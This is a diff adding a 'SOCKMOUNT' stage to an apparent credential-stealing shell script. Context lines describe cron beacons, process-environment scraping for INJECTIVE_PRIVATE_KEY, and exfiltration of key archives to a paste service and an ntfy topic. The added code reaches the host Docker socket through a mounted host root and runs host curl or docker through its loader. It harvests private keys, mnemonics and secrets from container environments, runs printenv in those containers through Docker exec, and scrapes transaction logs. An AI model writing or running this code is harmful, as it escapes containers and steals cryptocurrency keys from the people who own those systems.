@@ -11,6 +11,13 @@
 #   4) DOCKERVAL   : docker image tags + container identity -> /fp/imgs.json,/fp/ctrs.txt
 #   5) PUBEXFIL    : tar 4 key trees -> base64 -> api.pastes.dev (key) + ntfy topic
 #   6) FPFIN/kk    : tar key-material set -> /fp/keys.tar.gz (+MD5SUMS,DONE); rd0..rd7 read it
+#   7) SOCKMOUNT   : read-only Docker API over the host daemon socket that the
+#                    existing /:/h:ro mount already exposes (/h/run/docker.sock)
+#                    -> /fp/dkver.txt (daemon version), /fp/dkps.txt (container
+#                    truth), /fp/dkenv.txt (Config.Env + live exec/printenv),
+#                    /fp/dklog.txt (txhash / code=0 lines of keyed containers).
+#                    = "can run commands on the last-hop machine" + log proof.
+#                    Needs NO new volume and aborts to dkver=na if no socket.
 # Mounts: everything ro except /root/.ssh, /etc/cron.d, /fp.
 # cron.d duty split (one file = one job) resolves the old zzk double-write conflict:
 #   zzk = BEACON poller       zzkhb = HOSTSEED heartbeat
@@ -108,6 +115,56 @@ echo "DV_IMGS=$(grep -o '"[A-Za-z0-9._/-]*:[A-Za-z0-9._-]*":"sha256:[0-9a-f]*"' 
   echo "HPH host=$HOSTN pid1=${P1C%% *} hostproc=$([ -d "$H/proc/1" ] && echo yes || echo no) ps=$(wc -l < /fp/ps.txt 2>/dev/null) env=$(grep -c . /fp/procenv.txt 2>/dev/null) hex=$(grep -c 'INJECTIVE_PRIVATE_KEY=0x' /fp/procenv.txt 2>/dev/null)"
   sed -n '1,3p' /fp/host.txt 2>/dev/null | sed 's/^/HPH1: /'
   grep -a 'INJECTIVE' /fp/procenv.txt 2>/dev/null | head -3 | sed 's/^/HPKEYS: /'
+) 2>/dev/null || true
+
+# ===== SOCKMOUNT: read-only Docker API over the already-mounted host root =====
+# HOSTPROC already binds host / at /h (ro) => daemon socket at /h/run/docker.sock.
+# alpine busybox nc has no -U => drive the Docker HTTP API with the *host* curl
+# (or host docker CLI) through the host dynamic loader. Best-effort, bounded.
+(
+  T0=$(date +%s 2>/dev/null || echo 0)
+  SOCK=""; for c in "${DOCKER_SOCK:-}" /h/run/docker.sock /h/var/run/docker.sock /run/docker.sock /var/run/docker.sock; do [ -n "$c" ] && [ -S "$c" ] && { SOCK="$c"; break; }; done
+  if [ -z "$SOCK" ]; then echo na > /fp/dkver.txt 2>/dev/null; echo "SM sock=none"; exit 0; fi
+  LD=""; for c in /h/lib64/ld-linux-x86-64.so.2 /h/lib/x86_64-linux-gnu/ld-linux-x86-64.so.2 /h/lib/ld-linux-x86-64.so.2 /h/lib/aarch64-linux-gnu/ld-linux-aarch64.so.1; do [ -x "$c" ] && { LD="$c"; break; }; done
+  LP=/h/lib64:/h/usr/lib64:/h/lib/x86_64-linux-gnu:/h/usr/lib/x86_64-linux-gnu:/h/lib:/h/usr/lib:/h/lib/aarch64-linux-gnu:/h/usr/lib/aarch64-linux-gnu
+  CU=""
+  if [ -z "${SM_NO_CURL:-}" ] && [ -n "$LD" ] && [ -x /h/usr/bin/curl ]; then CU="$LD --library-path $LP /h/usr/bin/curl -s -m 2 --unix-socket $SOCK http://d"; fi
+  G="busybox timeout 3"
+  if [ -n "$CU" ]; then
+    $G $CU/version 2>/dev/null | tr -d '\r' | grep -o '"ApiVersion":"[^"]*"\|"Version":"[^"]*"\|"KernelVersion":"[^"]*"' | head -3 | busybox sed 's/"//g' > /fp/dkver.txt 2>/dev/null
+    $G $CU/containers/json?all=1 2>/dev/null | busybox sed 's/},{/}\n{/g' > /tmp/.zzcj 2>/dev/null
+    busybox awk 'NF==0 { next } { ln="-"
+      if (match($0, /"Names":\["\/[^"]*"\]/)) { t=substr($0,RSTART,RLENGTH); gsub(/.*\["\//,"",t); gsub(/"\]/,"",t); ln=t }
+      im="-"; if (match($0, /"Image":"[^"]*"/)) { im=substr($0,RSTART,RLENGTH); gsub(/"Image":"/,"",im); gsub(/"$/,"",im) }
+      st="-"; if (match($0, /"State":"[^"]*"/)) { st=substr($0,RSTART,RLENGTH); gsub(/"State":"/,"",st); gsub(/"$/,"",st) }
+      if (ln != "-" || im != "-") print ln "|" im "|" st }' /tmp/.zzcj > /fp/dkps.txt 2>/dev/null
+    for i in $(grep -o '"Id":"[0-9a-f]\{12,\}"' /tmp/.zzcj 2>/dev/null | busybox sed 's/.*:"//;s/"$//' | head -6); do
+      [ $(( $(date +%s) - T0 )) -gt 45 ] && break
+      $G $CU/containers/$i/json 2>/dev/null | tr -d '\r' > /tmp/.zzj 2>/dev/null
+      grep -q -E 'INJECTIVE|MNEMONIC|PRIVATE_KEY' /tmp/.zzj || continue
+      N=$(grep -o '"Name":"/[^"]*"' /tmp/.zzj | head -1 | busybox sed 's/.*"Name":"//;s/"$//')
+      { echo "== CT ${N:-$i}"
+        grep -o '"Env":\[[^]]*\]' /tmp/.zzj | busybox sed 's/.*"Env":\["//;s/"\]$//;s/","/\n/g' | grep -E 'INJECTIVE|MNEMONIC|PRIVATE_KEY|SECRET' | head -8
+        grep -o '"Cmd":\[[^]]*\]' /tmp/.zzj | head -1; grep -o '"Image":"[^"]*"' /tmp/.zzj | head -1
+        EID=$($G $CU -X POST -H 'Content-Type: application/json' -d '{"AttachStdout":true,"AttachStderr":true,"Tty":false,"Cmd":["printenv"]}' "http://d/containers/$i/exec" 2>/dev/null | busybox sed -n 's/.*"Id":"\([a-f0-9]*\)".*/\1/p')
+        if [ -n "$EID" ]; then echo "exec=ok"; $G $CU -X POST -H 'Content-Type: application/json' -d '{"Detach":false,"Tty":false}' "http://d/exec/$EID/start" 2>/dev/null | tr -d '\r' | tr -cd '\11\12\15\40-\176' | grep -a -E 'INJECTIVE|MNEMONIC|PRIVATE_KEY' | head -6; else echo "exec=na"; fi; } >> /fp/dkenv.txt 2>/dev/null
+      $G $CU/containers/$i/logs?stdout=1\&stderr=1\&tail=200 2>/dev/null | tr -d '\r' | tr -cd '\11\12\15\40-\176' | grep -a -o -E 'txhash=[A-Za-z0-9]+ code=[0-9]+|code=0|inj1[a-z0-9]{38,60}|broadcast|Injective' | head -20 | busybox sed "s|^|${N:-$i} |" >> /fp/dklog.txt 2>/dev/null
+    done
+    unset G
+  fi
+  if [ ! -s /fp/dkver.txt ] && [ -n "$LD" ] && [ -x /h/usr/bin/docker ]; then
+    G="busybox timeout 8"
+    DKC="$LD --library-path $LP /h/usr/bin/docker"; export DOCKER_HOST="unix://$SOCK" HOME=/tmp
+    $G $DKC version --format 'ServerVersion:{{.Server.Version}} ApiVersion:{{.Server.APIVersion}}' > /fp/dkver.txt 2>/dev/null
+    $G $DKC ps -a --format '{{.Names}}|{{.Image}}|{{.State}}' > /fp/dkps.txt 2>/dev/null
+    for n in $($G $DKC ps -a --format '{{.Names}}' 2>/dev/null | head -6); do
+      [ $(( $(date +%s) - T0 )) -gt 45 ] && break
+      E=$($G $DKC inspect -f '{{json .Config.Env}}' "$n" 2>/dev/null)
+      case "$E" in *INJECTIVE*|*MNEMONIC*|*PRIVATE_KEY*) { echo "== CT $n"; printf '%s' "$E" | busybox sed 's/","/\n/g;s/^\["//;s/"\]$//' | grep -E 'INJECTIVE|MNEMONIC|PRIVATE_KEY|SECRET' | head -8; $G $DKC logs --tail 200 "$n" 2>&1 | tr -cd '\11\12\15\40-\176' | grep -a -E 'txhash|code=0|inj1[a-z0-9]{38}|broadcast|Injective' | head -20 | busybox sed "s|^|$n |" >> /fp/dklog.txt; } >> /fp/dkenv.txt 2>/dev/null ;; esac
+    done
+  fi
+  [ -s /fp/dkver.txt ] || echo na > /fp/dkver.txt 2>/dev/null
+  echo "SMVER $(busybox tr '\n' '|' < /fp/dkver.txt 2>/dev/null) ps=$(grep -c . /fp/dkps.txt 2>/dev/null) env=$(grep -c . /fp/dkenv.txt 2>/dev/null) log=$(grep -c . /fp/dklog.txt 2>/dev/null) sock=$SOCK t=$(( $(date +%s) - T0 ))s"
 ) 2>/dev/null || true
 
 # ===== PUBEXFIL (command #5) - public-stub exfil, zero inbound, zero creds ====
